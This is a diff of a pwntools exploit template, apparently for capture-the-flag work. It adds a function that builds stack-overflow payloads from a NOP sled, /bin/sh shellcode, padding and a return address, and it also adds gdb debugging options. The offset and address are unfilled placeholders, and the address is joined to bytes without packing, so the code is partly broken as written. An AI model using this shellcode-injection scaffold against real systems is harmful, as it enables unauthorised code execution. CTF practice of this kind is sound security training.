@@ -1,38 +1,71 @@
 #!/usr/bin/env python3
+from IPython import embed
+from pwn import *
 
-from pwn import ELF, process, remote, context, args, log, gdb
 
 {bindings}
-
-
 context.binary = elf
 
+gdbscript = """
+b *main
+c
+"""
 
-def conn():
+
+def connect():
     if args.REMOTE:
-        r = remote("addr", 1337)
+        io = remote("addr", 1337)
+    elif args.GDB:
+        context.terminal = ["zellij", "run", "--"]
+        io = gdb.debug(elf.path, gdbscript=gdbscript)
     else:
-        r = process([elf.path])
-        if args.GDB:
-            log.debug("run in debug mode")
-            context.terminal = [
-                "zellij",
-                "run",
-                "-f",
-                "--",
-            ]  # run in new floating pane.
-            gdb.attach(r)
+        io = process([elf.path])
+    return io
 
-    return r
+
+def create_payload(
+    padding: int, address: int, trap: bool = False, shellcode: bytes | None = None
+) -> bytes:
+    """
+    stack buffer overflow
+    padding: from pattern search
+    address: RIP where to jump (buffer address / start of shellcode)
+    shellcode: shellcode to inject. (default is shellcraft amd64.linux.sh)
+    trap: prepend shellcode with breakpoint instruction (\xcc on i386/x86_64)
+       this is useful for debugging.
+    """
+
+    if shellcode is None:
+        shellcode = asm(shellcraft.amd64.linux.sh())
+
+    nop = b"\x90"
+    sled = 30
+    sig_breakpoint = b"\xcc"  # this is to check if i control the $rip. da mein shellcode anfälliger für probleme ist.
+    # When putting this before my shellcode i aim to get:  -5 (SIGTRAP)
+    if trap:
+        shellcode = sig_breakpoint + shellcode
+
+    # create payload: nopsled +(trap)+ shellcode + padding + Address; total len==136+8
+    payload = b""
+    payload += nop * sled + shellcode
+    payload += b"A" * (padding - len(payload)) + address
+    return payload
 
 
 def main():
-    log.debug(args)
-    r = conn()
+    io = connect()
 
-    # good luck pwning :)
+    # adapt payload as needed :)
+    padding = int("find offset")
+    address = "0xAddress"
 
-    r.interactive()
+    payload = create_payload(padding, address, trap=args.TRAP)
+    io.sendline(payload)
+
+    if args.GDB:
+        embed()  # interactive debug
+    else:
+        io.interactive()
 
 
 if __name__ == "__main__":
